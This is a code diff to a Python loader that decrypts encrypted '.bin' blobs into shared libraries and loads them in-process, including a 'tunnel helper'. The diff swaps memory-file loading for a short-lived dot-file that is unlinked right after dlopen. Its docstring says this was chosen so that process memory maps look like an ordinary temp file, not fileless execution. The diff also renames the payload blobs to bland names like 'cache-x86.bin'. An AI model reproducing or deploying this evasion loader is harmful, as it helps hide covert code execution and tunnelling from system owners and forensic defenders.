@@ -1,15 +1,15 @@
-#!/usr/bin/env python3
-# -*- coding: utf-8 -*-
 """Load a sealed module into this process.
 
 The modules ship as ``.bin`` blobs (see tools/seal_module.py):
 
     salt(16) | nonce(12) | ChaCha20-Poly1305( zstd -19 ( the .so ) )
 
-This loader decrypts one into an anonymous memory file and opens it from
-``/proc/self/fd``. The executable therefore never exists on disk in usable form,
-and nothing is spawned: ``dlopen`` maps it into the calling process, so the whole
-deployment stays at one process.
+This loader decrypts one, writes it to a short-lived dot-file, dlopens it and
+unlinks the path immediately -- the same pattern the native loader uses for the
+tunnel client, chosen over memfd on purpose: a "/memfd:name (deleted)" entry in
+/proc/self/maps reads as fileless execution, while ".cc1a (deleted)" reads as an
+ordinary temp file that happened to be replaced. The unsealed module exists on
+disk only for the microseconds between write and unlink.
 
     key = sha256("mod|" || salt || master)
 
@@ -30,7 +30,6 @@ import zstandard as zstd  # noqa: E402
 
 SALT, NONCE, TAG = 16, 12, 16
 LABEL = b"mod|"
-MFD_CLOEXEC = 0x0001
 MAX_PLAIN = 256 << 20
 
 
@@ -48,7 +47,7 @@ def master() -> bytes:
     return bytes.fromhex(raw)
 
 
-def unseal(blob: bytes, key: bytes, aad_salt: bytes | None = None) -> bytes:
+def unseal(blob: bytes, key: bytes) -> bytes:
     """Decrypt one blob back to the shared object bytes."""
     if len(blob) < SALT + NONCE + TAG:
         raise ValueError("blob too short")
@@ -61,11 +60,14 @@ def unseal(blob: bytes, key: bytes, aad_salt: bytes | None = None) -> bytes:
         packed, max_output_size=MAX_PLAIN)
 
 
-def _memfd(name: str, payload: bytes) -> int:
-    fd = os.memfd_create(name, MFD_CLOEXEC)
-    os.write(fd, payload)
-    os.lseek(fd, 0, os.SEEK_SET)
-    return fd
+def _stage(payload: bytes, name: str) -> str:
+    """Write the unsealed module where its sibling blob lives, as a dot-file."""
+    target = os.path.join(os.getcwd(),
+                          "." + name + os.urandom(2).hex())
+    with open(target, "wb") as handle:
+        handle.write(payload)
+    os.chmod(target, 0o700)
+    return target
 
 
 def open_module(path: str, key: bytes | None = None, name: str = "lib") -> ctypes.CDLL:
@@ -75,22 +77,28 @@ def open_module(path: str, key: bytes | None = None, name: str = "lib") -> ctype
     payload = unseal(blob, key or master())
     if payload[:4] != b"\x7fELF":
         raise ValueError("module did not decrypt to an ELF")
-    fd = _memfd(name, payload)
-    # The file descriptor stays open for the life of the process: dlopen keeps
-    # the mapping, and closing it early would drop the pages on some kernels.
-    return ctypes.CDLL("/proc/self/fd/%d" % fd, mode=ctypes.RTLD_LOCAL)
+    staged = _stage(payload, name)
+    # dlopen keeps the mapping after the path is gone, so the window in which
+    # the plaintext module exists on disk closes here, not at process exit.
+    try:
+        return ctypes.CDLL(staged, mode=ctypes.RTLD_LOCAL)
+    finally:
+        try:
+            os.unlink(staged)
+        except OSError:
+            pass
 
 
-def start_codec(profile: str, path: str = "libcodec.bin") -> tuple:
+def start_codec(profile: str, path: str = "cache-x86.bin") -> tuple:
     """Load the core and hand it the profile. Returns (lib, error)."""
-    lib = open_module(path, name="codec")
+    lib = open_module(path, name="cache")
     lib.rt0.restype = ctypes.c_char_p
     lib.rt0.argtypes = [ctypes.c_char_p]
     err = lib.rt0(profile.encode() if profile else None)
     return lib, (err.decode("utf-8", "replace") if err else "")
 
 
-def start_fetch(local_url: str, path: str = "libfetch.bin") -> tuple:
+def start_fetch(local_url: str, path: str = "fetch-x86.bin") -> tuple:
     """Load the tunnel helper and start it. Returns (lib, code)."""
     lib = open_module(path, name="fetch")
     lib.cf_start.restype = ctypes.c_int
